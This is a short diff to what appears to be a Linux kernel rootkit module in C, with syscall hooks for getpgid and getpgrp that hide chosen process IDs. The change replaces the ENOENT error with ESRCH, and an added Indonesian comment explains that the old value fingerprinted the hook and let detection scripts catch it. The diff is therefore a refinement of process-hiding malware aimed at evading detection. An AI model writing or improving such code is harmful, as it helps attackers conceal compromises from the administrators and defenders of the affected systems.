@@ -225,6 +225,8 @@ static notrace asmlinkage long hook_sysinfo(const struct pt_regs *regs)
     return ret;
 }
 
+/* getpgid/getpgrp: kernel hanya punya ESRCH; memakai ENOENT jadi sidik jari
+ * hook dan membuat errno-check di skrip meleset. */
 static notrace asmlinkage long hook_getpgid(const struct pt_regs *regs)
 {
     int pid = (int)regs->di;
@@ -236,7 +238,7 @@ static notrace asmlinkage long hook_getpgid(const struct pt_regs *regs)
     }
 
     if (should_hide_pid_by_int(pid))
-        return -ENOENT;
+        return -ESRCH;
 
     if (!orig_getpgid)
         return -ENOSYS;
@@ -247,7 +249,7 @@ static notrace asmlinkage long hook_getpgid(const struct pt_regs *regs)
 static notrace asmlinkage long hook_getpgrp(const struct pt_regs *regs)
 {
     if (current && should_hide_pid_by_int(current->tgid))
-        return -ENOENT;
+        return -ESRCH;
 
     if (!orig_getpgrp)
         return -ENOSYS;
